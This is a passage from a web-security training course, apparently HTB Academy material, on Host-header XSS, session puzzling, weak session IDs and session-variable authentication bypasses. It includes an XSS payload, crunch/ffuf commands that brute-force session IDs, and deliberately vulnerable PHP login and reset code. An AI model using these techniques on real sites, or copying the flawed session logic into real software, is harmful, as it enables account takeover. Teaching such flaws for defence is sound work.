+<span class="hljs-variable">$headers</span> = <span class="hljs-title function_ invoke__">getallheaders</span>();
+<span class="hljs-variable">$host_header</span> = <span class="hljs-variable">$headers</span>[<span class="hljs-string">'Host'</span>];
+<span class="hljs-meta">?&gt;</span>
+
+&lt;script src=<span class="hljs-string">"http://&lt;?php echo <span class="hljs-subst">$host_header</span> ?&gt;/test.js"</span>&gt;&lt;/script&gt;
+</code></pre></div><p>The web application uses the host header to construct a link for a script file. There is an obvious reflected XSS here, with a request like the following:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-keyword">GET</span> <span class="hljs-string">/index.php</span> <span class="hljs-meta">HTTP/1.1</span>
+<span class="hljs-attribute">Host</span><span class="hljs-punctuation">: </span>127.0.0.1"&gt;&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;script src="
+
+</code></pre></div><p>However, this reflected XSS vulnerability is unexploitable on its own since there is no easy way to force the victim's browser to inject the payload into the host header. Therefore, developers may ignore the issue and won't patch it. However, this vulnerability can quickly become exploitable in combination with web cache poisoning and potentially override headers. Therefore, it is important to patch issues like this, even if they appear unexploitable at first.</p>
+<p>Lastly, host header attacks are not always exploitable, as intermediary systems may reject requests or route them differently if the host header is manipulated. However, <code>a web application should never rely on other systems' configuration to protect itself from vulnerabilities</code>. Therefore, host header vulnerabilities must be fixed, even if they seem unlikely to be exploited in a real-world deployment setting.</p>
+</div></section>
+<section class="lesson" id="section-13" data-section="13"><div class="lesson-kicker">Bagian 13</div><h1>Introduction to Session Puzzling<a class="anchor" href="#section-13" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Sessions are essential in HTTP to provide context for actions taken by the user. As such, sessions are a common target of attackers, since stealing a user's active session allows them to effectively take over the victim's account. Therefore, vulnerabilities related to HTTP sessions often have a particularly high impact. In this module, we will discuss common vulnerabilities that arise from improper usage of session variables by a web application.</p>
+<hr>
+<h2 id="section-13-h2-1" class="anchored">HTTP is a stateless protocol</h2>
+<p>HTTP is a stateless protocol. In the <a href="https://www.rfc-editor.org/rfc/rfc7230" target="_blank" rel="noopener noreferrer">RFC7230</a> for HTTP/1.1 it says:</p>
+<div class="code-block"><div class="code-head"><span>txt</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-txt">HTTP is defined as a stateless protocol, meaning that each request message can be understood in isolation
+</code></pre></div><p>More specifically, this means that a request must not be viewed in the context of another request, but on its own. Requests are independent of each other. In a practical example, this means that in an online shop, a request to add an item to your cart and the subsequent request to process the payment are completely separate. So, how does the web application determine the total amount you need to pay for the items in your cart? Session variables, session tokens, and session cookies are used to provide the necessary context for performing related actions.</p>
+<p>On the other hand, protocols such as TCP are <code>stateful</code> since they maintain a state. TCP includes a sequence number that ensures packets are received in the correct order. Therefore, two TCP packets cannot be viewed in isolation, but rather in the context of each other.</p>
+<hr>
+<h2 id="section-13-h2-2" class="anchored">Stateful &amp; Stateless Session Tokens</h2>
+<p>Session tokens used in HTTP are generally either stateful or stateless. The difference lies in the amount of data stored on the web server. In stateful authentication, the server generates a random session token that identifies the client's session. The server then stores data linking the session token to the user in memory. For instance, a stateful session token in a cookie may look like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-attribute">Set-Cookie</span><span class="hljs-punctuation">: </span>PHPSESSID=hvplcmsh88ja77r3dutanmn68u;
+</code></pre></div><p>The server needs to store which user in the database this specific session token is linked to, in order to identify the user when presented with the session token. We can access the content of the session variables in PHP on the web server in the <code>/var/lib/php/sessions/</code> directory:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ls -la /var/lib/php/sessions/
+
+total 4
+drwx-wx-wt 1 root     root     62 Jan 29 10:55 .
+drwxr-xr-x 1 root     root     30 Jan 29 10:53 ..
+-rw------- 1 www-data www-data 35 Jan 29 10:55 sess_hvplcmsh88ja77r3dutanmn68u
+</code></pre></div><div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">cat /var/lib/php/sessions/sess_hvplcmsh88ja77r3dutanmn68u
+
+Username|s:8:"testuser";Active|b:1;
+</code></pre></div><p>In the above example, the session variables of our session ID contain a <code>Username</code> string set to <code>testuser</code>, and a boolean <code>Active</code> that indicates whether we are authenticated.</p>
+<p>On the other hand, stateless session tokens contain all the necessary information in the token itself. The token is protected using a cryptographic signature, ensuring that malicious actors cannot manipulate the data contained within the token to trick the web server. An example of stateless tokens are <a href="https://www.rfc-editor.org/rfc/rfc7519" target="_blank" rel="noopener noreferrer">JSON Web Tokens (JWTs)</a>. JWTs consist of three parts:</p>
+<ul>
+<li>General information about the JWT, including the signature algorithm</li>
+<li>The token body containing all information relating to the user's session</li>
+<li>The cryptographic signature protecting the token from manipulation</li>
+</ul>
+<p>A JWT in a cookie may look like this:</p>
+<div class="code-block"><div class="code-head"><span>http</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-http"><span class="hljs-attribute">Set-Cookie</span><span class="hljs-punctuation">: </span>auth_token=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiIxMjM0NTY3ODkwIiwibmFtZSI6Imh0Yi1zdGRudCIsImVtYWlsIjoiaHRiLXN0ZG50QGFjYWRlbXkuaHRiIiwidXNlcmlkIjo1fQ.SDV6L9UfR09hJ1C_hbRB1gWh-sjjqf_hYwOZG223Bkk
+</code></pre></div><p>JWTs contain base64-encoded data. We can use a website like <a href="https://jwt.io/" target="_blank" rel="noopener noreferrer">jwt.io</a> to inspect the session token. When doing so, we can see that the above token contains the following user data:</p>
+<div class="code-block"><div class="code-head"><span>json</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-json"><span class="hljs-punctuation">{</span>
+  <span class="hljs-attr">"sub"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"1234567890"</span><span class="hljs-punctuation">,</span>
+  <span class="hljs-attr">"name"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"htb-stdnt"</span><span class="hljs-punctuation">,</span>
+  <span class="hljs-attr">"email"</span><span class="hljs-punctuation">:</span> <span class="hljs-string">"htb-stdnt@academy.htb"</span><span class="hljs-punctuation">,</span>
+  <span class="hljs-attr">"userid"</span><span class="hljs-punctuation">:</span> <span class="hljs-number">5</span>
+<span class="hljs-punctuation">}</span>
+</code></pre></div><p>The <a href="https://academy.hackthebox.com/module/details/170" title="Tautan asli mengarah ke HTB Academy: /module/details/170" target="_blank" rel="noopener noreferrer">Attacking Authentication Mechanisms</a> module provides a more in-depth coverage of JWTs.</p>
+<hr>
+<h2 id="section-13-h2-3" class="anchored">Session Puzzling</h2>
+<p><a href="https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/06-Session_Management_Testing/08-Testing_for_Session_Puzzling" target="_blank" rel="noopener noreferrer">Session puzzling</a> is a vulnerability that results from improper handling of session variables. The impact and severity depend heavily on the specific web application.</p>
+<p>In PHP, stateful session tokens are used by default. After a session is created, the web server can store arbitrary data associated with the user's session in the <code>$_SESSION</code> array. Consider the following simplistic example:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php"><span class="hljs-meta">&lt;?php</span>
+<span class="hljs-keyword">require_once</span> (<span class="hljs-string">'db.php'</span>);
+<span class="hljs-title function_ invoke__">session_start</span>();
+
+<span class="hljs-comment">// logout</span>
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'logout'</span>])) {
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'user_id'</span>] = <span class="hljs-number">0</span>;
+	<span class="hljs-keyword">echo</span> <span class="hljs-string">"Logged out"</span>;
+	<span class="hljs-keyword">die</span>();
+}
+
+<span class="hljs-comment">// login</span>
+<span class="hljs-keyword">if</span>(<span class="hljs-title function_ invoke__">check_password</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'username'</span>], <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])) {
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'user_id'</span>] = <span class="hljs-title function_ invoke__">get_user_id</span>(<span class="hljs-variable">$username</span>);
+    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: profile.php"</span>);
+    <span class="hljs-keyword">die</span>();
+} <span class="hljs-keyword">else</span> {
+	<span class="hljs-keyword">echo</span> <span class="hljs-string">"Unauthorized"</span>;
+}
+
+<span class="hljs-meta">?&gt;</span>
+</code></pre></div><p>When we log in, the web server checks our username and password. If the login is successful, our user ID is stored in the session variables. We are then redirected to the post-login page. Accessing the post-login page directly without a prior login will likely not work, as the web server checks for a valid <code>user_id</code> in the session variables. Since we cannot manipulate session variables, we can access the post-login page only if we have previously logged in.</p>
+<p>However, this code still contains an issue. When logging out, the session is not destroyed; instead, the <code>user_id</code> is set to zero. This can be a problem if zero is a valid user ID, for instance, for the admin user. In that case, an attacker could log into his own account, log out, and then access <code>/profile.php</code> to find that he is logged in as the admin user:</p>
+<p><img class="md-image" src="../../assets/media/c8/c8338257120ee6f8.webp" alt="Status page showing &quot;logged in&quot; with username &quot;admin&quot; and description &quot;Secret Admin Information&quot;." width="989" height="219" loading="lazy" decoding="async" data-full="../../assets/media/c8/c8338257120ee6f8.webp" data-caption="Status page showing &quot;logged in&quot; with username &quot;admin&quot; and description &quot;Secret Admin Information&quot;."></p>
+<p>This would be a simple session puzzling vulnerability due to an unsafe default value, as the default value for the <code>user_id</code> parameter is the user ID of the admin user.</p>
+</div></section>
+<section class="lesson" id="section-14" data-section="14"><div class="lesson-kicker">Bagian 14</div><h1>Weak Session IDs<a class="anchor" href="#section-14" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>Even if session variables are handled correctly, attackers might be able to steal other users' sessions if the session IDs themselves are not secure. Session IDs need to be sufficiently long and unguessable to be considered secure. Otherwise, an attacker might be able to obtain another user's session ID and hijack their account by brute-forcing or guessing it.</p>
+<hr>
+<h2 id="section-14-h2-1" class="anchored">Short Session IDs</h2>
+<p>If session IDs are not sufficiently long, an attacker can brute-force other users' active sessions and thus take over their accounts. A minimum length of <code>16 bytes</code> is stated by <a href="https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html#session-id-length" target="_blank" rel="noopener noreferrer">OWASP</a>. This assumes that session IDs are unpredictable and random. Obviously, a session ID that is 16 bytes long is not secure if 12 of those bytes are fixed, since this would reduce the effective length down to 4 bytes, which is an insufficient length that can easily be brute-forced. Note that this is a measure of the underlying random value, not the string representation.</p>
+<p>Let's examine a practical example of this. After starting the exercise, we can see a web application with a login view. When logging in, the response contains our session ID, which is only four characters long:</p>
+<p><img class="md-image" src="../../assets/media/f6/f686c8aea7cce336.webp" alt="HTTP POST request to /login.php on shortids.htb. Includes username htb-stdnt and password Academy_student!. Response is 302 Found, sets cookie sessionID=..., and redirects to profile.php." width="1600" height="216" loading="lazy" decoding="async" data-full="../../assets/media/f6/f686c8aea7cce336.webp" data-caption="HTTP POST request to /login.php on shortids.htb. Includes username htb-stdnt and password Academy_student!. Response is 302 Found, sets cookie sessionID=..., and redirects to profile.php."></p>
+<p>A length of four characters is not long enough to provide proper security. To demonstrate this, let's brute-force all possible session IDs to see if we can hijack another logged-in user's session. From the cookie, we can deduce that the session ID consists of lowercase letters and digits.</p>
+<p>To create a wordlist, we can use <code>crunch</code>. We can install it using:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">sudo apt install crunch
+</code></pre></div><p>Afterward, we can create the wordlist we want using the following command:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">crunch 4 4 "abcdefghijklmnopqrstuvwxyz1234567890" -o wordlist.txt
+</code></pre></div><p>For more details on the syntax of crunch, check out the <a href="https://academy.hackthebox.com/module/details/20" title="Tautan asli mengarah ke HTB Academy: /module/details/20" target="_blank" rel="noopener noreferrer">Cracking Passwords with Hashcat</a> module.</p>
+<p>We can now use <code>ffuf</code> to fuzz all valid session IDs:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">ffuf -u http://127.0.0.1/profile.php -b 'sessionID=FUZZ' -w wordlist.txt -fc 302 -t 10
+
+        /'___\  /'___\           /'___\       
+       /\ \__/ /\ \__/  __  __  /\ \__/       
+       \ \ ,__\\ \ ,__\/\ \/\ \ \ \ ,__\      
+        \ \ \_/ \ \ \_/\ \ \_\ \ \ \ \_/      
+         \ \_\   \ \_\  \ \____/  \ \_\       
+          \/_/    \/_/   \/___/    \/_/       
+
+       v1.4.1-dev
+________________________________________________
+
+ :: Method           : GET
+ :: URL              : http://127.0.0.1/profile.php
+ :: Wordlist         : FUZZ: wordlist.txt
+ :: Header           : Cookie: sessionID=FUZZ
+ :: Follow redirects : false
+ :: Calibration      : false
+ :: Timeout          : 10
+ :: Threads          : 10
+ :: Matcher          : Response status: 200,204,301,302,307,401,403,405,500
+ :: Filter           : Response status: 302
+________________________________________________
+
+a7sh                    [Status: 200, Size: 2262, Words: 497, Lines: 67, Duration: 6ms]
+</code></pre></div><p>We found another valid session ID. After using it in Burp, we can see that we have successfully taken over the administrator's session:</p>
+<p><img class="md-image" src="../../assets/media/e5/e5916700f3f81ec5.webp" alt="HTTP GET request to /profile.php on shortids.htb with cookie sessionID=a7sh. Response shows status &quot;logged in&quot; with username &quot;admin&quot;." width="1600" height="240" loading="lazy" decoding="async" data-full="../../assets/media/e5/e5916700f3f81ec5.webp" data-caption="HTTP GET request to /profile.php on shortids.htb with cookie sessionID=a7sh. Response shows status &quot;logged in&quot; with username &quot;admin&quot;."></p>
+<hr>
+<h2 id="section-14-h2-2" class="anchored">Insufficient Randomness in Session IDs</h2>
+<p>In addition to being sufficiently long, session IDs need to be sufficiently random. If the randomness is insufficient or there are detectable patterns in the session IDs, an attacker may be able to brute-force other users' session IDs, as we did before. Randomness is generally measured using <code>entropy</code>. To be considered secure, session IDs should provide at least 64 bits of entropy according to <a href="https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html#session-id-entropy" target="_blank" rel="noopener noreferrer">OWASP</a>.</p>
+<p>If we log in to the web application, we can see that the server sets a sufficiently long session ID that looks random:</p>
+<p><img class="md-image" src="../../assets/media/81/8127853448e82870.webp" alt="HTTP POST request to /login.php on lowentropy.htb. Includes username htb-stdnt and password Academy_student!. Response is 302 Found, sets cookie sessionID=..., and redirects to profile.php." width="1600" height="218" loading="lazy" decoding="async" data-full="../../assets/media/81/8127853448e82870.webp" data-caption="HTTP POST request to /login.php on lowentropy.htb. Includes username htb-stdnt and password Academy_student!. Response is 302 Found, sets cookie sessionID=..., and redirects to profile.php."></p>
+<p>To analyze the entropy of session IDs, we can use <code>Burp Sequencer</code>. To do so, we right-click the login request in Burp and click on <code>Send to Sequencer</code>. Afterward, switch to the Sequencer Tab. Make sure that Burp automatically detected the session cookie in the <code>Token Location Within Response</code> field and that the <code>Cookie</code> option is selected. We could also specify a custom location if we wanted to analyze the entropy of a different field in the response. Afterward, start the live capture.</p>
+<p>Burp now sends many login requests to the web application and captures the session IDs for analysis. We should wait for Burp to collect at least 1000 session IDs to compute a meaningful result. Afterward, we can click on <code>Analyze</code> to view the results of the statistical analysis for all captured session IDs.</p>
+<p>In this case, we can see that Burp estimates the entropy of the session IDs to be about 14 bits, which is significantly too low to be considered secure. In a real-world engagement, this would be a finding, as it allows an attacker to brute-force active user sessions.</p>
+<p><img class="md-image" src="../../assets/media/a1/a1254a7de23c6b5e.webp" alt="Burp Sequencer interface showing live capture paused. Summary indicates &quot;extremely poor&quot; randomness with effective entropy estimated at 14 bits. Requests: 1111, Errors: 0." width="955" height="252" loading="lazy" decoding="async" data-full="../../assets/media/a1/a1254a7de23c6b5e.webp" data-caption="Burp Sequencer interface showing live capture paused. Summary indicates &quot;extremely poor&quot; randomness with effective entropy estimated at 14 bits. Requests: 1111, Errors: 0."></p>
+<p>Burp also displays a character position analysis. In this case, we can see that certain characters do not contribute to the overall entropy at all, meaning that these characters are fixed among all session IDs and not random:</p>
+<p><img class="md-image" src="../../assets/media/01/01c0873f04127213.webp" alt="Graph showing usable bits of entropy for character positions. Each token converted to 14 bits, with adjustments for compression. Bars indicate bits contributed by each position." width="1286" height="524" loading="lazy" decoding="async" data-full="../../assets/media/01/01c0873f04127213.webp" data-caption="Graph showing usable bits of entropy for character positions. Each token converted to 14 bits, with adjustments for compression. Bars indicate bits contributed by each position."></p>
+</div></section>
+<section class="lesson" id="section-15" data-section="15"><div class="lesson-kicker">Bagian 15</div><h1>Common Session Variables (Auth Bypass)<a class="anchor" href="#section-15" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>In our first instance of session puzzling, we will examine a basic scenario in which a session variable is reused in multiple places. Successfully identifying session puzzling vulnerabilities can be challenging. The process of identifying these types of vulnerabilities is similar to that for finding business logic vulnerabilities. We need to identify places where session variables are used and consider potential issues that could arise on the web server. Let's have a look at a basic example of common session variables that can lead to an authentication bypass.</p>
+<hr>
+<h2 id="section-15-h2-1" class="anchored">Identification</h2>
+<h4>Overview of the Web Application</h4>
+<p>The exercise below is a simple web application that provides login functionality. After logging in with the provided credentials, the application displays basic user information:</p>
+<p><img class="md-image" src="../../assets/media/ee/ee4387c56764565f.webp" alt="Status page showing &quot;logged in&quot; with username &quot;htb-stdnt&quot;. Description: &quot;This is the user for HackTheBox Academy students.&quot; Navigation includes Home, About, Contact, and Log out." width="1328" height="432" loading="lazy" decoding="async" data-full="../../assets/media/ee/ee4387c56764565f.webp" data-caption="Status page showing &quot;logged in&quot; with username &quot;htb-stdnt&quot;. Description: &quot;This is the user for HackTheBox Academy students.&quot; Navigation includes Home, About, Contact, and Log out."></p>
+<p>When logging back out, we can see that the application also provides a <code>Forgot password</code> functionality. After providing our username, we have to answer a security question:</p>
+<p><img class="md-image" src="../../assets/media/76/76a894200ad43555.webp" alt="Question prompt asking &quot;What is 2+2?&quot; with an answer input field and a &quot;Submit&quot; button." width="1274" height="250" loading="lazy" decoding="async" data-full="../../assets/media/76/76a894200ad43555.webp" data-caption="Question prompt asking &quot;What is 2+2?&quot; with an answer input field and a &quot;Submit&quot; button."></p>
+<p>After answering the question correctly, we are allowed to set a new password for the account. Let's try to access another user's account by resetting their password. When trying to set the username <code>admin</code>, we can see the admin user's security question:</p>
+<p><img class="md-image" src="../../assets/media/5d/5d5540e25aed0312.webp" alt="Security question asking What is your first pet's name? with an answer input field and a Submit button.'" width="1234" height="298" loading="lazy" decoding="async" data-full="../../assets/media/5d/5d5540e25aed0312.webp" data-caption="Security question asking What is your first pet's name? with an answer input field and a Submit button.'"></p>
+<p>Unfortunately, we do not know the answer to that question. So instead, let's analyze the network traffic to see if we can identify a session puzzling vulnerability.</p>
+<h4>Analyzing Session Variables</h4>
+<p>When analyzing the network traffic generated during a password reset flow, we can see that there are multiple steps:</p>
+<ul>
+<li>In the first step, we provide the user name</li>
+<li>In the second step, we provide the answer to the security question</li>
+<li>In the third step, we provide the new password</li>
+</ul>
+<p>Since these steps are handled in subsequent HTTP requests and the answers to the previous steps are not included in the follow-up requests, we can deduce that session variables are used to store user information. More specifically, when we supply the response to the security question, our request does not contain the username. However, the backend needs to know our user information to verify that our response was correct. Therefore, it is likely that user information was stored in the session variables:</p>
+<p><img class="md-image" src="../../assets/media/b2/b2483de25440dbe4.webp" alt="HTTP POST request to /reset_2.php on csv_authbypass.htb. Includes answer 4 and session cookie. Response is 302 Found, redirects to reset_3.php." width="1600" height="254" loading="lazy" decoding="async" data-full="../../assets/media/b2/b2483de25440dbe4.webp" data-caption="HTTP POST request to /reset_2.php on csv_authbypass.htb. Includes answer 4 and session cookie. Response is 302 Found, redirects to reset_3.php."></p>
+<p>We can verify this by sending the same request again without the session cookie. We are now getting redirected back to the login page, and a new session is created:</p>
+<p><img class="md-image" src="../../assets/media/f1/f1b8098c4c444621.webp" alt="HTTP POST request to /reset_2.php on csv_authbypass.htb. Includes answer 4. Response is 302 Found, sets session cookie, and redirects to login.php." width="1600" height="276" loading="lazy" decoding="async" data-full="../../assets/media/f1/f1b8098c4c444621.webp" data-caption="HTTP POST request to /reset_2.php on csv_authbypass.htb. Includes answer 4. Response is 302 Found, sets session cookie, and redirects to login.php."></p>
+<p>So, after analyzing the traffic, we now know that session variables are used in the multi-part password reset flow to store information about the user. The next question is: how do we identify and exploit a vulnerability?</p>
+<hr>
+<h2 id="section-15-h2-2" class="anchored">Exploitation</h2>
+<p>In the previous subsection, we identified that the first step of the password reset process makes the backend store user information in session variables. How could we exploit that?</p>
+<p>The first approach could be to attempt to bypass the security question altogether. We can first send the username <code>admin</code> to the endpoint <code>/reset_1.php</code>, which would cause the web server to store the admin user in the session variables. If there is no additional check, we could maybe access the password reset endpoint <code>/reset_3.php</code> directly, skipping the security question. Let's try this by first setting our username to <code>admin</code> with the following request:</p>
+<p><img class="md-image" src="../../assets/media/87/873e225db248d8f7.webp" alt="HTTP POST request to /reset_1.php on csv_authbypass.htb. Includes username admin. Response is 302 Found, sets session cookie, and redirects to reset_2.php." width="1600" height="273" loading="lazy" decoding="async" data-full="../../assets/media/87/873e225db248d8f7.webp" data-caption="HTTP POST request to /reset_1.php on csv_authbypass.htb. Includes username admin. Response is 302 Found, sets session cookie, and redirects to reset_2.php."></p>
+<p>We can see that we get a fresh session cookie and are redirected to the second step. Let's now use that session to attempt a password reset directly at <code>/reset_3.php</code>, thereby skipping the security question:</p>
+<p><img class="md-image" src="../../assets/media/3a/3ab6e3d0b3ec0175.webp" alt="HTTP POST request to /reset_3.php on csv_authbypass.htb. Includes password P@ssw0rd!. Response is 302 Found, redirects to login.php with message &quot;Please complete Phase 2 first&quot;." width="1600" height="279" loading="lazy" decoding="async" data-full="../../assets/media/3a/3ab6e3d0b3ec0175.webp" data-caption="HTTP POST request to /reset_3.php on csv_authbypass.htb. Includes password P@ssw0rd!. Response is 302 Found, redirects to login.php with message &quot;Please complete Phase 2 first&quot;."></p>
+<p>The web server informs us that we need to complete phase 2 (the security question) first and redirects us back to the login page. So that apparently did not work.</p>
+<p>Another potential vulnerability is the reuse of the same session variable for both the password reset and authentication processes. If successful authentication stores the logged-in user in the same session variable that the web server uses for the password reset process, we might be able to bypass authentication entirely.</p>
+<p>To test for that, click on <code>Forgot Password?</code> and enter the username <code>admin</code>. Afterward, access the post-login endpoint at <code>/profile.php</code> directly. We are now logged in as the admin user by exploiting our first session puzzling vulnerability.</p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Make sure that you understand why this vulnerability exists on the backend. The web server checks whether a user is logged in by checking whether the session variables contain a valid username. However, the same session variable is used in the password reset process, allowing us to set the username with the password reset functionality and then bypass the authentication check. </p>
+    </div>
+</div>
+<p>In simplified code, the vulnerability manifests as follows. The first phase of the password reset process in <code>reset_1.php</code> sets the session variable <code>Username</code> to the username provided by the user:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+	<span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: reset_2.php"</span>);
+	<span class="hljs-keyword">exit</span>;
+}
+
+&lt;SNIP&gt;
+</code></pre></div><p>The authentication process utilizes the same session variable, and authentication in <code>profile.php</code> only checks if this session variable is set:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-keyword">if</span>(!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Username'</span>])){
+    <span class="hljs-title function_ invoke__">header</span>(<span class="hljs-string">"Location: login.php"</span>);
+	<span class="hljs-keyword">exit</span>;
+  }
+
+&lt;SNIP&gt;
+</code></pre></div></div></section>
+<section class="lesson" id="section-16" data-section="16"><div class="lesson-kicker">Bagian 16</div><h1>Premature Session Population (Auth Bypass)<a class="anchor" href="#section-16" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><p>The second instance of session puzzling does not result from common session variables, as in the previous example, but rather from the premature population of session variables. This means the web server stores data in session variables before a process is complete or its result is known. In our example case, this leads to an authentication bypass.</p>
+<hr>
+<h2 id="section-16-h2-1" class="anchored">Identification</h2>
+<p>When starting the exercise below, we are presented with a slightly altered application compared to the previous section. The <code>Forgot Password?</code> functionality has been removed, simplifying the web application.</p>
+<p>Let's start by analyzing the login process, as we already know that it stores data in session variables. After a successful login, we are redirected to <code>/profile.php</code>, which displays account information similar to that in the previous section. However, the login flow for a failed login attempt is slightly different. We are redirected to <code>/login.php?failed=1</code> and the login page displays an error message:</p>
+<p><img class="md-image" src="../../assets/media/db/db4cc75146956929.webp" alt="Sign-in page with fields for username and password, &quot;Remember me&quot; checkbox, and &quot;Sign in&quot; button. Warning message: &quot;Login failed for user admin&quot;." width="1214" height="337" loading="lazy" decoding="async" data-full="../../assets/media/db/db4cc75146956929.webp" data-caption="Sign-in page with fields for username and password, &quot;Remember me&quot; checkbox, and &quot;Sign in&quot; button. Warning message: &quot;Login failed for user admin&quot;."></p>
+<p>This is interesting, as the redirect results in a separate request, to which the response contains the username sent in the login request. Since the request triggered by the redirect does not contain the username in any parameter, we can deduce that the web server stores the user in session variables. We can confirm this by sending a request to <code>/login.php?failed=1</code> without a valid session cookie and observing how the error message changes:</p>
+<p><img class="md-image" src="../../assets/media/98/98830296c4d261a5.webp" alt="HTTP GET request to /login.php?failed=1 on psp_authbypass.htb. Response includes HTML with a dismissible alert: &quot;Warning! Login failed for user!&quot;." width="1600" height="387" loading="lazy" decoding="async" data-full="../../assets/media/98/98830296c4d261a5.webp" data-caption="HTTP GET request to /login.php?failed=1 on psp_authbypass.htb. Response includes HTML with a dismissible alert: &quot;Warning! Login failed for user!&quot;."></p>
+<p>We can see that the error message has changed and no longer contains a username. This confirms that session variables are used to store the user, even for a failed login attempt.</p>
+<hr>
+<h2 id="section-16-h2-2" class="anchored">Exploitation</h2>
+<p>We identified that the session variables are populated even when the login attempt fails. If the web server does not properly clear the session variable, we should be able to access the post-login page even after a failed login attempt. However, sending a request to <code>/profile.php</code> after a failed login attempt does not work, as we are just redirected back to the login view.</p>
+<p>Since a failed login results in a redirect to <code>/login.php?failed=1</code>, it is possible that the web server only cleans up the session variable when the <code>failed</code> parameter is set. So we could bypass authentication by attempting an invalid login, then dropping the redirect, and finally accessing the post-login page. To do so, we first attempt an invalid login for the <code>admin</code> user:</p>
+<p><img class="md-image" src="../../assets/media/7b/7b491b1b63ea849a.webp" alt="HTTP POST request to /login.php on psp_authbypass.htb. Includes username admin and password asd. Response is 302 Found, sets session cookie, and redirects to login.php?failed=1." width="1600" height="274" loading="lazy" decoding="async" data-full="../../assets/media/7b/7b491b1b63ea849a.webp" data-caption="HTTP POST request to /login.php on psp_authbypass.htb. Includes username admin and password asd. Response is 302 Found, sets session cookie, and redirects to login.php?failed=1."></p>
+<p>We can then take note of the session cookie and use it to access the application as the admin user:</p>
+<p><img class="md-image" src="../../assets/media/62/628074079d41bbf5.webp" alt="HTTP GET request to /profile.php on psp_authbypass.htb with session cookie. Response shows status &quot;logged in&quot; with username &quot;admin&quot;." width="1600" height="243" loading="lazy" decoding="async" data-full="../../assets/media/62/628074079d41bbf5.webp" data-caption="HTTP GET request to /profile.php on psp_authbypass.htb with session cookie. Response shows status &quot;logged in&quot; with username &quot;admin&quot;."></p>
+<div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Again, make sure that it is clear why this vulnerability exists. The web server populates the session variable prematurely before the login process is complete to display the username in the warning. The session variable is only cleared after a redirect, which an attacker can drop, leading to an authentication bypass. </p>
+    </div>
+</div>
+<p>In simplified code, the vulnerability results like this. The login process sets the session variables that determine whether a user is authenticated before the result of the authentication is known, which is before the user's password is checked. The variables are only unset if the redirect to <code>/login.php?failed=1</code> is sent:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">&lt;SNIP&gt;
+
+<span class="hljs-keyword">if</span>(<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Submit'</span>])){
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Username'</span>] = <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'Username'</span>];
+	<span class="hljs-variable">$_SESSION</span>[<span class="hljs-string">'Active'</span>] = <span class="hljs-literal">true</span>;
+
+	<span class="hljs-comment">// check user credentials</span>
